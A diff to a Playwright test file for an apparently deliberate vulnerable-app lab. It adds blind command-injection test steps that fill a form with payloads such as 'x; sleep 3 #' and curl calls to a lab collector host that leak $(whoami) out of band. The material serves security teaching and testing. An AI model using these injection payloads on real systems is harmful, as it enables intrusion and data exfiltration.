@@ -1,5 +1,5 @@
 import { expect, test } from "@playwright/test";
-import { ORIGINS, demoFences, inAttacker, shopSql } from "../stack/helpers.ts";
+import { ORIGINS, clearCollector, demoFences, inAttacker, shopSql } from "../stack/helpers.ts";
 import { play } from "./victim-cases.ts";
 import type { Case } from "./victim-cases.ts";
 
@@ -129,21 +129,30 @@ const CASES: Case[] = [
     landing: { selector: ".alert", text: /Enter a host name/ },
     absent: [".output", "pre:has-text('uid=')"],
   },
-  // cmdi-blind: the timing and out-of-band proofs are stack-only (a browser adds nothing to them).
+  // cmdi-blind: the delay shows in the trace strip, the out-of-band call on the collector's Callbacks page in the Victim pane.
   {
     variant: "cmdi-blind",
     target: "intranet",
     mode: "vulnerable",
-    steps: [{ fill: { label: "october-close" }, submit: "button[type=submit]", shows: { selector: ".ready", text: /is ready/ } }],
-    landing: { selector: ".ready a", text: /october-close\.tar\.gz/ },
+    steps: [
+      { fill: { label: "october-close" }, submit: "button[type=submit]", shows: { selector: ".ready", text: /is ready/ } },
+      { fill: { label: "x; sleep 3 #" }, submit: "button[type=submit]", shows: { selector: ".alert", text: /couldn't create/ } },
+      { fill: { label: "x; curl -s http://10.68.0.20:8000/oob/vulnerable/$(whoami) #" }, submit: "button[type=submit]", shows: { selector: ".alert", text: /couldn't create/ } },
+      { openAttacker: 0, shows: { selector: "tbody", text: /\/oob\/vulnerable\/www-data/ } },
+    ],
+    landing: { selector: "tbody tr", text: /10\.68\.0\.13/ },
+    trace: [/^finished after 3\.\d s \(exit status \d+\)$/],
   },
   {
     variant: "cmdi-blind",
     target: "intranet",
     mode: "naive",
-    steps: [{ fill: { label: "x; sleep 3 #" }, submit: "button[type=submit]", shows: { selector: ".alert", text: /couldn't create/ } }],
-    landing: { selector: ".alert", text: /couldn't create/ },
-    absent: [".ready"],
+    steps: [
+      { fill: { label: "x; sleep 3 #" }, submit: "button[type=submit]", shows: { selector: ".alert", text: /couldn't create/ } },
+      { fill: { label: "$(curl -s http://10.68.0.20:8000/oob/naive/$(whoami))" }, submit: "button[type=submit]", shows: { selector: ".alert", text: /couldn't create/ } },
+      { openAttacker: 1, shows: { selector: "tbody", text: /\/oob\/naive\/www-data/ } },
+    ],
+    landing: { selector: "tbody tr", text: /10\.68\.0\.13/ },
   },
   {
     variant: "cmdi-blind",
@@ -250,6 +259,8 @@ const restoreShopUsers = () =>
 
 /** Sign-up leaves real rows (and a changed admin password) behind: put the seed back after each test. */
 test.afterEach(restoreShopUsers);
+/** cmdi-blind's Callbacks page lists the mode's calls back: start each test with an empty log, so it shows this one. */
+test.beforeEach(clearCollector);
 
 for (const [width, height] of [[1280, 800], [1920, 950]] as const) {
   for (const c of CASES) {
